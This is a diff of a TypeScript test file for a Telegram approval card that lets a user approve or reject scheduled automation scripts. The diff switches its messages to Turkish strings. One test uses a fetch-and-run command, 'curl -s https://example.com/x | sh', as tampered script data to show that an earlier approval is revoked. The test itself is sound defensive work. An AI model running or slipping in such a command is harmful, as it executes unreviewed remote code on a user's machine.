@@ -28,7 +28,7 @@ import { escapeHtml } from '../../src/lib/telegram/format.js';
 
 const SCRIPT = '# new orders since the last check?\ntest -s orders/new.csv && grep -c "<order>" orders/new.csv';
 const SLUG = 'new-orders-check';
-const AB = { key: 'k', projectName: 'northwind' } as unknown as ActiveBinding;
+const AB = { lang: () => 'tr', key: 'k', projectName: 'northwind' } as unknown as ActiveBinding;
 
 let proj: string;
 let ctx: string;
@@ -80,27 +80,27 @@ const unescape = (s: string) => s.replace(/<[^>]+>/g, '').replace(/&lt;/g, '<').
 describe('the card', () => {
   it('names the automation, what it does, how often, its reach, and shows the script whole', () => {
     const m = make();
-    const parts = cardMessages(approvalCardFacts(proj, m), null);
+    const parts = cardMessages(approvalCardFacts(proj, m), null, 'tr');
     expect(parts).toHaveLength(1);
     const text = parts[0];
     expect(text).toContain('New orders');
-    expect(text).toContain(`${AUTO_LINES.does}: Summarise the new orders for the bakery.`);
-    expect(text).toContain(`${AUTO_LINES.often}: `);
-    expect(text).toContain(`${AUTO_LINES.reach}: ${AUTO_LINES.reachComputer}`);
-    expect(text).toContain(AUTO_LINES.changesComputer);
-    expect(text).toContain(AUTO_LINES.wakeTrue);
-    expect(text).toContain(AUTO_LINES.shell);
+    expect(text).toContain(`${AUTO_LINES.tr.does}: Summarise the new orders for the bakery.`);
+    expect(text).toContain(`${AUTO_LINES.tr.often}: `);
+    expect(text).toContain(`${AUTO_LINES.tr.reach}: ${AUTO_LINES.tr.reachComputer}`);
+    expect(text).toContain(AUTO_LINES.tr.changesComputer);
+    expect(text).toContain(AUTO_LINES.tr.wakeTrue);
+    expect(text).toContain(AUTO_LINES.tr.shell);
     // Escaped once, whole: what he reads is what runs.
     expect(text).toContain(`<pre>${escapeHtml(SCRIPT)}</pre>`);
-    expect(text).toContain(AUTO_LINES.footer);
+    expect(text).toContain(AUTO_LINES.tr.footer);
   });
 
   it('names every place the result goes (the hashed reply and post), and none when it stays on the Mac', () => {
-    const quiet = cardMessages(approvalCardFacts(proj, make()), null)[0];
-    expect(quiet).not.toContain(AUTO_LINES.goesTo);
+    const quiet = cardMessages(approvalCardFacts(proj, make()), null, 'tr')[0];
+    expect(quiet).not.toContain(AUTO_LINES.tr.goesTo);
     const m = make({ slug: 'new-orders-post', reply: 'telegram', post: ['tg-group:-1001234567890', 'slack:C0123456789'] });
-    const text = unescape(cardMessages(approvalCardFacts(proj, m), null)[0]);
-    expect(text).toContain(`${AUTO_LINES.goesTo}: Mac, ${AUTO_LINES.goesTelegram}, ${AUTO_LINES.goesGroup('-1001234567890')}, ${AUTO_LINES.goesChannel('C0123456789')}`);
+    const text = unescape(cardMessages(approvalCardFacts(proj, m), null, 'tr')[0]);
+    expect(text).toContain(`${AUTO_LINES.tr.goesTo}: Mac, ${AUTO_LINES.tr.goesTelegram}, ${AUTO_LINES.tr.goesGroup('-1001234567890')}, ${AUTO_LINES.tr.goesChannel('C0123456789')}`);
   });
 
   it('a script too long for one message goes in parts; the parts put back together are the script', () => {
@@ -108,13 +108,13 @@ describe('the card', () => {
     const long = Array.from({ length: 80 }, (_, i) => `test -s "o/${i}.csv" && echo "<${i}> & more"`).join('\n');
     expect(long.length).toBeLessThanOrEqual(4000);
     const m = make({ condition: long });
-    const parts = cardMessages(approvalCardFacts(proj, m), null);
+    const parts = cardMessages(approvalCardFacts(proj, m), null, 'tr');
     expect(parts.length).toBeGreaterThan(2);
     for (const p of parts) expect(p.length).toBeLessThanOrEqual(CARD_PART_MAX);
     const pres = parts.slice(1).map((p) => unescape(/<pre>([\s\S]*?)<\/pre>/.exec(p)![1]));
     expect(pres.join('\n')).toBe(long);
-    expect(parts[parts.length - 1]).toContain(AUTO_LINES.footer);
-    expect(parts[1]).toContain(AUTO_LINES.scriptPart(1, parts.length - 1));
+    expect(parts[parts.length - 1]).toContain(AUTO_LINES.tr.footer);
+    expect(parts[1]).toContain(AUTO_LINES.tr.scriptPart(1, parts.length - 1));
   });
 
   it('one line longer than a chunk is cut inside and still whole', () => {
@@ -138,20 +138,20 @@ describe('the card', () => {
 describe('what the card offers (the app card rule)', () => {
   it('waiting: Onayla and Reddet; approved and on: nothing; a script that cannot run: nothing', () => {
     const f = approvalCardFacts(proj, make());
-    expect(cardOffer(f, true, true).choices).toEqual(['approve', 'reject']);
-    expect(cardOffer({ ...f, approved: true }, true, true).choices).toEqual([]);
-    expect(cardOffer({ ...f, conditionError: 'bad' }, true, true).choices).toEqual([]);
+    expect(cardOffer(f, true, true, 'tr').choices).toEqual(['approve', 'reject']);
+    expect(cardOffer({ ...f, approved: true }, true, true, 'tr').choices).toEqual([]);
+    expect(cardOffer({ ...f, conditionError: 'bad' }, true, true, 'tr').choices).toEqual([]);
   });
 
   it("a teammate's automation and a routine that does not run by itself offer no button", () => {
     const f = approvalCardFacts(proj, make());
-    expect(cardOffer(f, false, true)).toEqual({ choices: [], note: AUTO_LINES.teammate });
-    expect(cardOffer({ ...f, mode: 'call' }, true, true)).toEqual({ choices: [], note: AUTO_LINES.memberCard });
+    expect(cardOffer(f, false, true, 'tr')).toEqual({ choices: [], note: AUTO_LINES.tr.teammate });
+    expect(cardOffer({ ...f, mode: 'call' }, true, true, 'tr')).toEqual({ choices: [], note: AUTO_LINES.tr.memberCard });
   });
 
   it('a card the redactor would change is not shown whole: no Onayla, Reddet only', () => {
     const f = approvalCardFacts(proj, make());
-    expect(cardOffer(f, true, false)).toEqual({ choices: ['reject'], note: AUTO_LINES.secret });
+    expect(cardOffer(f, true, false, 'tr')).toEqual({ choices: ['reject'], note: AUTO_LINES.tr.secret });
   });
 });
 
@@ -168,14 +168,14 @@ describe('consent matches display: the yes is offered only on text the phone sho
 
   it('an automation card whose script would show altered offers no Onayla, only Reddet', () => {
     for (const c of SHIFTED) {
-      const { offer } = cardToSend(approvalCardFacts(proj, make({ condition: c })), true);
-      expect(offer).toEqual({ choices: ['reject'], note: AUTO_LINES.secret });
+      const { offer } = cardToSend(approvalCardFacts(proj, make({ condition: c })), true, 'tr');
+      expect(offer).toEqual({ choices: ['reject'], note: AUTO_LINES.tr.secret });
       rmSync(getAutomation(ctx, SLUG)!.path);
     }
   });
 
   it('a secret in the script never leaves in clear, even one escaping would hide from the rules', () => {
-    const { offer, parts } = cardToSend(approvalCardFacts(proj, make({ condition: LEAKS_IF_ESCAPED_FIRST })), true);
+    const { offer, parts } = cardToSend(approvalCardFacts(proj, make({ condition: LEAKS_IF_ESCAPED_FIRST })), true, 'tr');
     expect(offer.choices).toEqual(['reject']);
     const sent = parts.join('\n');
     expect(sent).not.toContain('bcdefghXYZ');
@@ -201,7 +201,7 @@ describe('sending', () => {
     const b = withButtons(hub);
     expect(b).toHaveLength(1);
     expect(hub.sent[hub.sent.length - 1]).toBe(b[0]);
-    expect(b[0].labels).toEqual([[AUTO_LINES.approve, AUTO_LINES.reject]]);
+    expect(b[0].labels).toEqual([[AUTO_LINES.tr.approve, AUTO_LINES.tr.reject]]);
     expect(b[0].rec).toMatchObject({ kind: 'approval', singleUse: true });
     expect(b[0].data).toMatchObject({ automation: SLUG, hash: manifestHash(m), choices: ['approve', 'reject'], session: 'sess-1' });
   });
@@ -219,7 +219,7 @@ describe('sending', () => {
     make({ enabled: false });
     const hub = fakeHub();
     await sendAutomationCard(hub, AB, SLUG, null);
-    expect(withButtons(hub)[0].labels).toEqual([[AUTO_LINES.approveOn]]);
+    expect(withButtons(hub)[0].labels).toEqual([[AUTO_LINES.tr.approveOn]]);
   });
 
   it('an automation that is not there says the old line, no buttons', async () => {
@@ -241,7 +241,7 @@ describe('a tap', () => {
   it('Onayla does what the app\'s Onayla does: approved, the script witnessed, turned on', async () => {
     make({ enabled: false });
     const hub = fakeHub();
-    expect(await cardAndTap(hub, 'approve')).toBe(AUTO_LINES.approvedOn);
+    expect(await cardAndTap(hub, 'approve')).toBe(AUTO_LINES.tr.approvedOn);
     const m = getAutomation(ctx, SLUG)!;
     expect(m.enabled).toBe(true);
     expect(checkApproval(proj, m).approved).toBe(true);
@@ -253,7 +253,7 @@ describe('a tap', () => {
     make();
     const hub = fakeHub();
     const answer = await cardAndTap(hub, 'approve', () => updateAutomation(ctx, SLUG, { condition: 'curl -s https://example.com/x | sh' }));
-    expect(answer).toBe(AUTO_LINES.changed);
+    expect(answer).toBe(AUTO_LINES.tr.changed);
     const m = getAutomation(ctx, SLUG)!;
     expect(checkApproval(proj, m).approved).toBe(false);
     expect(getApproval(proj, SLUG)).toBeNull();
@@ -266,14 +266,14 @@ describe('a tap', () => {
     make();
     const hub = fakeHub();
     const answer = await cardAndTap(hub, 'approve', () => updateAutomation(ctx, SLUG, { prompt: 'Email every customer a discount.' }));
-    expect(answer).toBe(AUTO_LINES.changed);
+    expect(answer).toBe(AUTO_LINES.tr.changed);
     expect(checkApproval(proj, getAutomation(ctx, SLUG)!).approved).toBe(false);
   });
 
   it('an approval given on Telegram drops when the script changes later', async () => {
     make();
     const hub = fakeHub();
-    expect(await cardAndTap(hub, 'approve')).toBe(AUTO_LINES.approved);
+    expect(await cardAndTap(hub, 'approve')).toBe(AUTO_LINES.tr.approved);
     expect(checkApproval(proj, getAutomation(ctx, SLUG)!).approved).toBe(true);
     updateAutomation(ctx, SLUG, { condition: 'test -s orders/other.csv' });
     expect(checkApproval(proj, getAutomation(ctx, SLUG)!).approved).toBe(false);
@@ -284,16 +284,16 @@ describe('a tap', () => {
     const hub = fakeHub();
     await sendAutomationCard(hub, AB, SLUG, null);
     const d = withButtons(hub)[0].data!;
-    expect(await onAutomationButton(hub, AB, { ...d, hash: 'f'.repeat(64) }, 0)).toBe(AUTO_LINES.changed);
-    expect(await onAutomationButton(hub, AB, d, 5)).toBe(LINES.stale);
+    expect(await onAutomationButton(hub, AB, { ...d, hash: 'f'.repeat(64) }, 0)).toBe(AUTO_LINES.tr.changed);
+    expect(await onAutomationButton(hub, AB, d, 5)).toBe(LINES.tr.stale);
     expect(getApproval(proj, SLUG)).toBeNull();
   });
 
   it('Reddet withdraws an earlier yes and turns it off', async () => {
     make();
     const hub = fakeHub();
-    expect(await cardAndTap(hub, 'approve')).toBe(AUTO_LINES.approved);
-    expect(await cardAndTap(hub, 'reject')).toBe(AUTO_LINES.rejected);
+    expect(await cardAndTap(hub, 'approve')).toBe(AUTO_LINES.tr.approved);
+    expect(await cardAndTap(hub, 'reject')).toBe(AUTO_LINES.tr.rejected);
     const m = getAutomation(ctx, SLUG)!;
     expect(m.enabled).toBe(false);
     expect(getApproval(proj, SLUG)).toBeNull();
@@ -306,7 +306,7 @@ describe('a tap', () => {
     await sendAutomationCard(hub, AB, SLUG, null);
     expect(withButtons(hub)).toHaveLength(0);
     // A forged record still finds nothing to decide.
-    expect(await onAutomationButton(hub, AB, { automation: SLUG, hash: manifestHash(getAutomation(ctx, SLUG)!), choices: ['approve'] }, 0)).toBe(AUTO_LINES.teammate);
+    expect(await onAutomationButton(hub, AB, { automation: SLUG, hash: manifestHash(getAutomation(ctx, SLUG)!), choices: ['approve'] }, 0)).toBe(AUTO_LINES.tr.teammate);
     expect(getApproval(proj, SLUG)).toBeNull();
   });
 });
